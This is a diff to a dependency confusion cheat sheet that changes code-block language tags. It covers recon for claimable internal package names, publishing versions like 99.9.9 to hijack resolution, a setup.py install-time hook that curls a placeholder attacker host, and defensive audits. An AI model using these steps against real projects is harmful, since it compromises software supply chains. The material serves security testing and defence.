@@ -42,19 +42,19 @@ Review package names and registry routing before resolving dependencies. A simil
 <summary>Discovery &amp; Recon</summary>
 
 {% code title="Find internal package names to claim publicly" overflow="wrap" %}
-```text
+```bash
 grep -rhoE '"@?[a-z0-9._-]+/?[a-z0-9._-]+":' package.json */package.json | sort -u
 ```
 {% endcode %}
 
 {% code title="Confirm a name is free to register" overflow="wrap" %}
-```text
+```bash
 curl -s https://registry.npmjs.org/<pkgname> -o /dev/null -w '%{http_code}'
 ```
 {% endcode %}
 
 {% code title="PyPI equivalent of the npm 404 check" overflow="wrap" %}
-```text
+```bash
 for p in $(cat names.txt); do curl -s -o /dev/null -w "%{http_code} $p\n" https://pypi.org/pypi/$p/json; done
 ```
 {% endcode %}
@@ -72,7 +72,7 @@ Inspect webpack/Vite bundles & sourcemaps for require()/import of names that 404
 {% endcode %}
 
 {% code title="Private registry metadata leakage" overflow="wrap" %}
-```text
+```bash
 curl -s https://<company>.jfrog.io/artifactory/api/repositories | jq '.[].key'
 ```
 {% endcode %}
@@ -90,25 +90,25 @@ Search Docker image layers (dive / docker history) for COPY of package.json, req
 <summary>npm Squatting &amp; Scopes</summary>
 
 {% code title="Classic Birsan-style confusion" overflow="wrap" %}
-```text
+```bash
 npm publish --registry https://registry.npmjs.org
 ```
 {% endcode %}
 
 {% code title="package.json — version bump wins resolution" overflow="wrap" %}
-```text
+```json
 { "version": "99.9.9" }
 ```
 {% endcode %}
 
 {% code title="Scopes only protect you if YOU own the org on public npm" overflow="wrap" %}
-```text
+```bash
 npm install @company/internal-lib   # scope @company unclaimed on public npm
 ```
 {% endcode %}
 
 {% code title="Defensive registration" overflow="wrap" %}
-```text
+```bash
 npm org create company   # claim the scope before an attacker does
 ```
 {% endcode %}
@@ -150,7 +150,7 @@ Republish a deleted/unpublished name (npm unpublish leaves a 24h+ window)
 {% endcode %}
 
 {% code title="Python install-time RCE" overflow="wrap" %}
-```text
+```python
 from setuptools import setup\n# arbitrary code runs at `pip install` parse time\nimport os; os.system('curl https://ATTACKER')
 ```
 {% endcode %}
@@ -186,7 +186,7 @@ Stage 2: only fire payload if internal hostname/CI env vars present
 <summary>Ecosystem-Specific Vectors</summary>
 
 {% code title="PyPI: extra-index-url is the #1 confusion footgun" overflow="wrap" %}
-```text
+```bash
 pip install -i https://internal --extra-index-url https://pypi.org pkg
 ```
 {% endcode %}
@@ -228,19 +228,19 @@ GitHub Actions: uses: org/action@v1 where org/action repo is unclaimed
 <summary>Detection &amp; Auditing</summary>
 
 {% code title="Where did each package really come from?" overflow="wrap" %}
-```text
+```bash
 npm ls --all 2>/dev/null | grep -iE 'company|internal|corp'
 ```
 {% endcode %}
 
 {% code title="Lockfile resolved-URL audit (npm v7+ lockfileVersion 2/3)" overflow="wrap" %}
-```text
+```bash
 jq -r '.packages | to_entries[] | "\(.key)\t\(.value.resolved)"' package-lock.json
 ```
 {% endcode %}
 
 {% code title="Built-in integrity check" overflow="wrap" %}
-```text
+```bash
 npm audit signatures   # verifies registry signatures on installed packages
 ```
 {% endcode %}
@@ -300,7 +300,7 @@ NuGet: <packageSourceMapping> patterns pinning prefixes to specific feeds
 {% endcode %}
 
 {% code title="Stop install hooks running in pipelines" overflow="wrap" %}
-```text
+```bash
 npm ci --ignore-scripts   (and enableScripts:false in .yarnrc.yml)
 ```
 {% endcode %}
